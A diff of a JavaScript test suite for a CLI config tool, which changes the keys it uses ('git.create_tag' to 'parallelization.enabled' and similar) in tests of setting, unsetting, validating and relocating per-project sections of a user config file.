-  assert.deepEqual(gtext(g), { workflow: { max_plan_tasks: 6 }, projects: { [p]: { git: { create_tag: false }, review: { consult: { tier: 'cheap' } } } } });
+  assert.deepEqual(r.changed.map((c) => c.key), ['parallelization.enabled', 'review.triggers.plan.tier']);
+  assert.deepEqual(gtext(g), { workflow: { max_plan_tasks: 6 }, projects: { [p]: { parallelization: { enabled: false }, review: { triggers: { plan: { tier: 'cheap' } } } } } });
   assert.equal(existsSync(join(p, '.planning')), false, 'no project file or folder made');
   // the same value again changes nothing, and writes nothing
   const bytes = readFileSync(g);
-  const again = runIn(p, ['set', 'git.create_tag=false'], g);
+  const again = runIn(p, ['set', 'parallelization.enabled=false'], g);
   assert.deepEqual([again.ok, again.changed, again.section], [true, [], p]);
   assert.deepEqual(readFileSync(g), bytes);
 });
@@ -2320,7 +2238,7 @@ test('set in a project with no file makes its section, leaves the top level as i
 test('a save that changes nothing makes no section and no file', () => {
   const p = scratchProject();
   const g = join(dir, 'save-nochange.json');
-  const r = runIn(p, ['unset', 'git.create_tag'], g);
+  const r = runIn(p, ['unset', 'parallelization.enabled'], g);
   assert.deepEqual([r.ok, r.removed], [true, []]);
   assert.equal(existsSync(g), false);
 });
@@ -2328,31 +2246,31 @@ test('a save that changes nothing makes no section and no file', () => {
 test('a project with an origin is saved under its repo name, and a section found by folder path moves there', () => {
   const p = repoProject();
   const g = join(dir, 'save-move.json');
-  writeFileSync(g, JSON.stringify({ projects: { '/elsewhere': { git: { auto_branch: 'auto' } } } }));
-  assert.equal(runIn(p, ['set', 'git.create_tag=false', 'workflow.max_plan_tasks=3'], g).section, p);
+  writeFileSync(g, JSON.stringify({ projects: { '/elsewhere': { git: { on_protected: 'refuse' } } } }));
+  assert.equal(runIn(p, ['set', 'parallelization.enabled=false', 'workflow.max_plan_tasks=3'], g).section, p);
   gitIn(p, 'remote', 'add', 'origin', 'git@github.com:Octo/Toolshed.git');
-  const moved = runIn(p, ['set', 'git.on_land_cleanup=false'], g);
+  const moved = runIn(p, ['set', 'parallelization.use_worktrees=false'], g);
   assert.deepEqual([moved.ok, moved.section, moved.moved_from], [true, 'github.com/octo/toolshed', p]);
   assert.deepEqual(gtext(g).projects, {
-    '/elsewhere': { git: { auto_branch: 'auto' } },
-    'github.com/octo/toolshed': { git: { create_tag: false, on_land_cleanup: false }, workflow: { max_plan_tasks: 3 } },
+    '/elsewhere': { git: { on_protected: 'refuse' } },
+    'github.com/octo/toolshed': { parallelization: { enabled: false, use_worktrees: false }, workflow: { max_plan_tasks: 3 } },
   });
   // and a later save is found by that name
-  const later = runIn(p, ['set', 'git.create_tag=true'], g);
+  const later = runIn(p, ['set', 'parallelization.enabled=true'], g);
   assert.deepEqual([later.section, later.moved_from], ['github.com/octo/toolshed', undefined]);
 });
 
 test('an unconverted project\'s save goes to its old file and makes no section', () => {
   const p = scratchProject();
   mkdirSync(join(p, '.planning'));
-  writeFileSync(join(p, '.planning', 'config.json'), JSON.stringify({ git: { auto_branch: 'auto' } }));
+  writeFileSync(join(p, '.planning', 'config.json'), JSON.stringify({ git: { on_protected: 'refuse' } }));
   const g = join(dir, 'save-old.json');
-  const r = runIn(p, ['set', 'git.create_tag=false'], g);
+  const r = runIn(p, ['set', 'parallelization.enabled=false'], g);
   assert.deepEqual([r.ok, r.file, r.section], [true, '.planning/config.json', undefined]);
-  assert.deepEqual(JSON.parse(readFileSync(join(p, '.planning', 'config.json'), 'utf8')), { git: { auto_branch: 'auto', create_tag: false } });
+  assert.deepEqual(JSON.parse(readFileSync(join(p, '.planning', 'config.json'), 'utf8')), { git: { on_protected: 'refuse' }, parallelization: { enabled: false } });
   assert.equal(existsSync(g), false);
-  const gone = runIn(p, ['unset', 'git.auto_branch'], g);
-  assert.deepEqual([gone.ok, gone.file, gone.removed], [true, '.planning/config.json', ['git.auto_branch']]);
+  const gone = runIn(p, ['unset', 'git.on_protected'], g);
+  assert.deepEqual([gone.ok, gone.file, gone.removed], [true, '.planning/config.json', ['git.on_protected']]);
   assert.equal(existsSync(g), false);
 });
 
@@ -2360,41 +2278,41 @@ test('a project with a section and an old file saves into the section, and the o
   const p = scratchProject();
   mkdirSync(join(p, '.planning'));
   const old = join(p, '.planning', 'config.json');
-  writeFileSync(old, '{"git":{"auto_branch":"auto"}}');
+  writeFileSync(old, '{"git":{"on_protected":"refuse"}}');
   const g = join(dir, 'save-both.json');
   writeFileSync(g, JSON.stringify({ projects: { [p]: { workflow: { max_plan_tasks: 2 } } } }));
-  const r = runIn(p, ['set', 'git.create_tag=false'], g);
+  const r = runIn(p, ['set', 'parallelization.enabled=false'], g);
   assert.deepEqual([r.ok, r.section], [true, p]);
-  assert.equal(readFileSync(old, 'utf8'), '{"git":{"auto_branch":"auto"}}');
-  assert.deepEqual(gtext(g).projects[p], { workflow: { max_plan_tasks: 2 }, git: { create_tag: false } });
+  assert.equal(readFileSync(old, 'utf8'), '{"git":{"on_protected":"refuse"}}');
+  assert.deepEqual(gtext(g).projects[p], { workflow: { max_plan_tasks: 2 }, parallelization: { enabled: false } });
 });
 
 test('--file naming the project\'s own file is the project, and another --file path is written as the plain file it is', () => {
   const p = scratchProject();
   const g = join(dir, 'save-file.json');
-  const own = runIn(p, ['set', '--file', join(p, '.planning', 'config.json'), 'git.create_tag=false'], g);
+  const own = runIn(p, ['set', '--file', join(p, '.planning', 'config.json'), 'parallelization.enabled=false'], g);
   assert.deepEqual([own.ok, own.section], [true, p]);
   const other = join(dir, 'elsewhere-config.json');
   writeFileSync(other, '{}');
-  const plain = runIn(p, ['set', '--file', other, 'git.create_tag=true'], g);
+  const plain = runIn(p, ['set', '--file', other, 'parallelization.enabled=true'], g);
   assert.deepEqual([plain.ok, plain.file, plain.section], [true, other, undefined]);
-  assert.deepEqual(JSON.parse(readFileSync(other, 'utf8')), { git: { create_tag: true } });
+  assert.deepEqual(JSON.parse(readFileSync(other, 'utf8')), { parallelization: { enabled: true } });
   assert.deepEqual(Object.keys(gtext(g)), ['projects']);
 });
 
 test('--global writes the top level and cannot reach the project sections', () => {
   const p = scratchProject();
   const g = join(dir, 'save-global.json');
-  writeFileSync(g, JSON.stringify({ projects: { [p]: { git: { create_tag: false } } } }));
-  const r = runIn(p, ['set', '--global', 'git.auto_branch=auto'], g);
+  writeFileSync(g, JSON.stringify({ projects: { [p]: { parallelization: { enabled: false } } } }));
+  const r = runIn(p, ['set', '--global', 'git.on_protected=refuse'], g);
   assert.equal(r.ok, true, JSON.stringify(r));
-  assert.deepEqual(gtext(g), { projects: { [p]: { git: { create_tag: false } } }, git: { auto_branch: 'auto' } });
-  assert.equal(runIn(p, ['set', '--global', `projects.${p}.git.create_tag=true`], g).reason, 'invalid');
+  assert.deepEqual(gtext(g), { projects: { [p]: { parallelization: { enabled: false } } }, git: { on_protected: 'refuse' } });
+  assert.equal(runIn(p, ['set', '--global', `projects.${p}.parallelization.enabled=true`], g).reason, 'invalid');
   for (const key of ['projects', `projects.${p}`]) {
     const u = runIn(p, ['unset', '--global', key], g);
     assert.deepEqual([u.ok, u.reason], [false, 'invalid'], key);
   }
-  assert.deepEqual(gtext(g).projects, { [p]: { git: { create_tag: false } } });
+  assert.deepEqual(gtext(g).projects, { [p]: { parallelization: { enabled: false } } });
 });
 
 test('a user file that will not parse, or has projects that is not an object, is not written over', () => {
@@ -2402,7 +2320,7 @@ test('a user file that will not parse, or has projects that is not an object, is
   for (const text of ['{ nope', '[1]', '{"projects":[]}', `{"projects":{${JSON.stringify(p)}:"x"}}`]) {
     const g = join(dir, 'save-torn.json');
     writeFileSync(g, text);
-    const r = runIn(p, ['set', 'git.create_tag=false'], g);
+    const r = runIn(p, ['set', 'parallelization.enabled=false'], g);
     assert.equal(r.ok, false, text);
     assert.ok(['read', 'invalid'].includes(r.reason), `${text}: ${r.reason}`);
     assert.equal(readFileSync(g, 'utf8'), text);
@@ -2412,7 +2330,7 @@ test('a user file that will not parse, or has projects that is not an object, is
 
 test('with no usable absolute user config path the save is refused as a user-only key is', () => {
   const p = scratchProject();
-  const r = runIn(p, ['set', 'git.create_tag=false'], 'relative-global.json');
+  const r = runIn(p, ['set', 'parallelization.enabled=false'], 'relative-global.json');
   assert.deepEqual([r.ok, r.reason], [false, 'invalid']);
   assert.match(r.detail, /absolute user config path/);
   assert.equal(existsSync(join(p, 'relative-global.json')), false);
@@ -2424,11 +2342,11 @@ test('a symlinked user file is still a link after a save, and its target holds t
   const link = join(dir, 'link.json');
   writeFileSync(real, '{"workflow":{"max_plan_tasks":6}}');
   symlinkSync(real, link);
-  const r = runIn(p, ['set', 'git.create_tag=false'], link);
+  const r = runIn(p, ['set', 'parallelization.enabled=false'], link);
   assert.equal(r.ok, true, JSON.stringify(r));
   assert.equal(lstatSync(link).isSymbolicLink(), true);
   assert.equal(readlinkSync(link), real);
-  assert.deepEqual(gtext(real), { workflow: { max_plan_tasks: 6 }, projects: { [p]: { git: { create_tag: false } } } });
+  assert.deepEqual(gtext(real), { workflow: { max_plan_tasks: 6 }, projects: { [p]: { parallelization: { enabled: false } } } });
 });
 
 test('two projects saving at the same moment both keep their section', async () => {
@@ -2452,32 +2370,32 @@ test('two projects saving at the same moment both keep their section', async () 
 test('unset takes a key out of the project\'s section and leaves the rest', () => {
   const p = scratchProject();
   const g = join(dir, 'unset-section.json');
-  writeFileSync(g, JSON.stringify({ git: { create_tag: true }, projects: { [p]: { git: { create_tag: false, auto_branch: 'auto' } } } }));
-  const r = runIn(p, ['unset', 'git.create_tag', 'git.nothing'], g);
-  assert.deepEqual([r.ok, r.section, r.removed], [true, p, ['git.create_tag']]);
-  assert.deepEqual(gtext(g), { git: { create_tag: true }, projects: { [p]: { git: { auto_branch: 'auto' } } } });
+  writeFileSync(g, JSON.stringify({ parallelization: { enabled: true }, projects: { [p]: { parallelization: { enabled: false, use_worktrees: false } } } }));
+  const r = runIn(p, ['unset', 'parallelization.enabled', 'git.nothing'], g);
+  assert.deepEqual([r.ok, r.section, r.removed], [true, p, ['parallelization.enabled']]);
+  assert.deepEqual(gtext(g), { parallelization: { enabled: true }, projects: { [p]: { parallelization: { use_worktrees: false } } } });
 });
 
 test('validate with no flag checks the project\'s settings wherever they are', () => {
   const p = scratchProject();
   const g = join(dir, 'validate-section.json');
-  writeFileSync(g, JSON.stringify({ projects: { [p]: { git: { create_tag: 'maybe' } } } }));
+  writeFileSync(g, JSON.stringify({ projects: { [p]: { parallelization: { enabled: 'maybe' } } } }));
   const bad = runIn(p, ['validate'], g);
-  assert.deepEqual([bad.ok, bad.section, bad.errors.map((e) => e.key)], [false, p, ['git.create_tag']]);
+  assert.deepEqual([bad.ok, bad.section, bad.errors.map((e) => e.key)], [false, p, ['parallelization.enabled']]);
   assert.equal(runIn(scratchProject(), ['validate'], g).ok, true, 'a project with nothing set has nothing wrong');
   const old = scratchProject();
   mkdirSync(join(old, '.planning'));
-  writeFileSync(join(old, '.planning', 'config.json'), '{"git":{"create_tag":"maybe"}}');
+  writeFileSync(join(old, '.planning', 'config.json'), '{"parallelization":{"enabled":"maybe"}}');
   const oldAnswer = runIn(old, ['validate'], g);
-  assert.deepEqual([oldAnswer.ok, oldAnswer.section, oldAnswer.errors.map((e) => e.key)], [false, undefined, ['git.create_tag']]);
+  assert.deepEqual([oldAnswer.ok, oldAnswer.section, oldAnswer.errors.map((e) => e.key)], [false, undefined, ['parallelization.enabled']]);
 });
 
 test('get names the section it read, and a key only a project can set is refused at the top with the new advice', () => {
   const p = scratchProject();
   const g = join(dir, 'get-section.json');
-  writeFileSync(g, JSON.stringify({ projects: { [p]: { git: { create_tag: false } } } }));
-  assert.equal(runIn(p, ['get', 'git.create_tag'], g).section, p);
-  assert.equal('section' in runIn(scratchProject(), ['get', 'git.create_tag'], g), false);
+  writeFileSync(g, JSON.stringify({ projects: { [p]: { parallelization: { enabled: false } } } }));
+  assert.equal(runIn(p, ['get', 'parallelization.enabled'], g).section, p);
+  assert.equal('section' in runIn(scratchProject(), ['get', 'parallelization.enabled'], g), false);
   const r = runIn(p, ['set', '--global', 'git.release_files=true'], g);
   assert.equal(r.ok, false);
   assert.match(r.detail[0].error, /set it without --global instead/);
